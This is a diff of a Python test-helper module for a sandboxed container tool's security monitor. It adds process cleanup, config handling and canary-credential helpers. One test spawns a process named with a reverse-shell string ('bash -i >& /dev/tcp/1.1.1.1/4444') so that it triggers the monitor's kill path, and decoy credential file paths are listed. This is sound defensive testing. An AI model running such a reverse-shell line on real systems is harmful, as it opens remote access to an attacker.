@@ -15,10 +15,10 @@ from pathlib import Path
 
 import pytest
 
-from support.helpers import container_prefix, exec_in
+from support.helpers import container_config_get, container_prefix, exec_in
 
 
-def get_container_name_from_workspace(workspace):
+def get_container_name_from_workspace(workspace, slot=1):
     """Generate expected container name from workspace path.
 
     Matches Go implementation in internal/session/naming.go:
@@ -31,7 +31,7 @@ def get_container_name_from_workspace(workspace):
     # Generate SHA256 hash and take first 8 characters
     hash_digest = hashlib.sha256(abs_path.encode()).hexdigest()[:8]
     # Container name format: <prefix><workspace-hash>-<slot>
-    return f"{container_prefix()}{hash_digest}-1"
+    return f"{container_prefix()}{hash_digest}-{slot}"
 
 
 def get_container_state(name):
@@ -500,12 +500,14 @@ def direct_read_output(proc):
     return f"\n--- dd ({status}) ---\n{proc.log.read() or '(no output)'}"
 
 
-def cleanup_container(name, coi_binary):
+def cleanup_container(name, coi_binary, env=None, timeout=30, capture_output=False):
     """Force cleanup container."""
     subprocess.run(
         [coi_binary, "container", "delete", name, "--force"],
-        timeout=30,
+        timeout=timeout,
+        capture_output=capture_output,
         check=False,
+        env=env,
     )
 
 
@@ -547,6 +549,22 @@ MALICIOUS_ONELINERS = [
 # ------------------------------------------------------------------ #
 
 
+def reap_process(proc):
+    """Terminate a `coi shell` and wait for it to actually exit, escalating to
+    SIGKILL. A bare terminate() is fire-and-forget: the shell's own teardown
+    can still be running when the next test starts its container, starving it
+    (coi#529: a log-rotation test got zero events this way)."""
+    proc.terminate()
+    try:
+        proc.wait(timeout=15)
+    except subprocess.TimeoutExpired:
+        proc.kill()
+        try:
+            proc.wait(timeout=10)
+        except subprocess.TimeoutExpired:
+            pass
+
+
 def start_shell(test_workspace, coi_binary, slot, extra_args=()):
     """Start a monitored `coi shell` in the given slot, wait until Running, and
     let the monitoring baseline stabilize. Returns (container_name, proc)."""
@@ -568,11 +586,15 @@ def start_shell(test_workspace, coi_binary, slot, extra_args=()):
     container_name = (
         get_container_name_from_workspace(test_workspace).rsplit("-", 1)[0] + f"-{slot}"
     )
-    if not wait_for_container_running(container_name):
-        proc.terminate()
-        pytest.fail(f"Container {container_name} did not start")
-    # Let the monitoring baseline stabilize before injecting.
-    time.sleep(10)
+    try:
+        if not wait_for_container_running(container_name):
+            pytest.fail(f"Container {container_name} did not start")
+        # Let the monitoring baseline stabilize before injecting.
+        time.sleep(10)
+    except BaseException:
+        # The caller never sees proc when the start fails.
+        reap_process(proc)
+        raise
     return container_name, proc
 
 
@@ -617,30 +639,34 @@ def trigger_critical_and_wait_kill(coi_binary, test_workspace, slot, kill_timeou
     container_name = (
         get_container_name_from_workspace(test_workspace).rsplit("-", 1)[0] + f"-{slot}"
     )
-    if not wait_for_container_running(container_name):
-        proc.terminate()
-        pytest.fail(f"Container {container_name} did not start")
-    time.sleep(10)  # let the monitoring baseline stabilize
-    subprocess.Popen(
-        [
-            "incus",
-            "exec",
-            container_name,
-            "--",
-            "bash",
-            "-c",
-            "exec -a 'bash -i >& /dev/tcp/1.1.1.1/4444' sleep 30",
-        ],
-        stdout=subprocess.DEVNULL,
-        stderr=subprocess.DEVNULL,
-    )
-    time.sleep(5)
-    killed = False
-    for _ in range(kill_timeout):
-        time.sleep(1)
-        if container_absent(container_name):
-            killed = True
-            break
+    try:
+        if not wait_for_container_running(container_name):
+            pytest.fail(f"Container {container_name} did not start")
+        time.sleep(10)  # let the monitoring baseline stabilize
+        subprocess.Popen(
+            [
+                "incus",
+                "exec",
+                container_name,
+                "--",
+                "bash",
+                "-c",
+                "exec -a 'bash -i >& /dev/tcp/1.1.1.1/4444' sleep 30",
+            ],
+            stdout=subprocess.DEVNULL,
+            stderr=subprocess.DEVNULL,
+        )
+        time.sleep(5)
+        killed = False
+        for _ in range(kill_timeout):
+            time.sleep(1)
+            if container_absent(container_name):
+                killed = True
+                break
+    except BaseException:
+        # The caller never sees proc when the start fails.
+        reap_process(proc)
+        raise
     return proc, container_name, killed
 
 
@@ -964,12 +990,7 @@ def run_exec_pattern_test(
     PROC_EVENT_EXEC fires with the right cmdline without requiring the actual
     binary to be installed in the container.
     """
-    config_path = Path.home() / ".coi" / "config.toml"
-    backup = config_path.read_text() if config_path.exists() else None
-
-    config_path.parent.mkdir(parents=True, exist_ok=True)
-    config_path.write_text(
-        """
+    config = """
 [network]
 mode = "open"
 
@@ -983,32 +1004,7 @@ file_read_rate_mb_per_sec = 1000
 process_count_threshold = 9999
 process_spawn_rate_threshold = 9999
 """
-    )
-
-    container_name = (
-        get_container_name_from_workspace(str(test_workspace)).rsplit("-", 1)[0] + f"-{slot}"
-    )
-    proc = subprocess.Popen(
-        [
-            coi_binary,
-            "shell",
-            "--workspace",
-            str(test_workspace),
-            "--slot",
-            str(slot),
-            "--debug",
-        ],
-        stdout=subprocess.DEVNULL,
-        stderr=subprocess.DEVNULL,
-    )
-
-    try:
-        assert wait_for_container_running(container_name), (
-            f"Container {container_name} did not start"
-        )
-
-        time.sleep(3)  # allow security monitor and PROC_EVENTS to initialise
-
+    with monitored_shell(test_workspace, coi_binary, slot, config) as (container_name, _):
         # exec -a sets argv[0] of sleep to the suspicious signature so the
         # proc_event watcher sees the right cmdline without needing the binary.
         # PROC_EVENT_EXEC fires once per execve; the proc-connector subscription
@@ -1057,13 +1053,6 @@ process_spawn_rate_threshold = 9999
         assert proc_events[0].get("level") == "high", (
             f"Expected HIGH for {pattern_name}, got: {proc_events[0].get('level')}"
         )
-    finally:
-        proc.terminate()
-        if backup:
-            config_path.write_text(backup)
-        elif config_path.exists():
-            config_path.unlink()
-        cleanup_container(container_name, coi_binary)
 
 
 def coi_session_logs(container_name, tail=4000):
@@ -1179,8 +1168,8 @@ def monitored_shell(test_workspace, coi_binary, slot, config, extra_args=()):
     """Write config to ~/.coi/config.toml, start a monitored `coi shell` in
     slot, wait until Running and let the baseline settle. Yields
     (container_name, holders): processes appended to holders are terminated on
-    exit. The container is deleted and the config restored on every path,
-    including a start failure."""
+    exit. The shell is reaped, the container deleted and the config restored
+    on every path, including a start failure."""
     config_path = Path.home() / ".coi" / "config.toml"
     backup = config_path.read_text() if config_path.exists() else None
     container_name = (
@@ -1197,7 +1186,7 @@ def monitored_shell(test_workspace, coi_binary, slot, config, extra_args=()):
         for h in holders:
             h.terminate()
         if proc is not None:
-            proc.terminate()
+            reap_process(proc)
         try:
             cleanup_container(container_name, coi_binary)
         finally:
@@ -1249,3 +1238,51 @@ def wait_for_monitor_command_threats(coi_binary, container_name, destination, ma
         if found or time.monotonic() >= deadline:
             return found
         time.sleep(2)
+
+
+CANARY_PATHS = [
+    "/home/code/password.txt",
+    "/home/code/.aws/credentials.bak",
+    "/home/code/.ssh/id_rsa_prod",
+]
+
+# Prints "<mode> <owner>:<group> <path>" and "<sha256>  <path>" per canary file
+# that exists.
+CANARY_PROBE = (
+    f"for f in {' '.join(CANARY_PATHS)}; do "
+    "if [ -e $f ]; then stat -c '%a %U:%G %n' $f; sha256sum $f; fi; done"
+)
+
+
+def canary_config(**monitoring):
+    """Return a config with open network, monitoring on (alerts never pause or
+    kill) and the given extra [monitoring] keys, as TOML literals."""
+    extra = "".join(f"{k} = {v}\n" for k, v in monitoring.items())
+    return (
+        '[network]\nmode = "open"\n\n[monitoring]\nenabled = true\n'
+        f"auto_pause_on_high = false\nauto_kill_on_critical = false\n{extra}"
+    )
+
+
+def recorded_canaries(container_name):
+    """Return {path: sha256} of the canary files coi recorded on the container."""
+    value = container_config_get(container_name, "user.coi.canaries")
+    assert value is not None, f"cannot read the config of {container_name}"
+    return {c["path"]: c["sha256"] for c in json.loads(value or "[]")}
+
+
+def wait_for_recorded_canaries(container_name, timeout=90, poll_interval=0.5):
+    """Poll recorded_canaries until it is not empty and return it. The record is
+    the last step of planting, so the files are there by then."""
+    deadline = time.monotonic() + timeout
+    while time.monotonic() < deadline:
+        recorded = recorded_canaries(container_name)
+        if recorded:
+            return recorded
+        time.sleep(poll_interval)
+    raise AssertionError(f"no canary files recorded on {container_name} within {timeout}s")
+
+
+def probed_canary_hashes(output):
+    """Return {path: sha256} from CANARY_PROBE's output."""
+    return {p: h for h, p in re.findall(r"^([0-9a-f]{64})  (\S+)$", output, re.MULTILINE)}
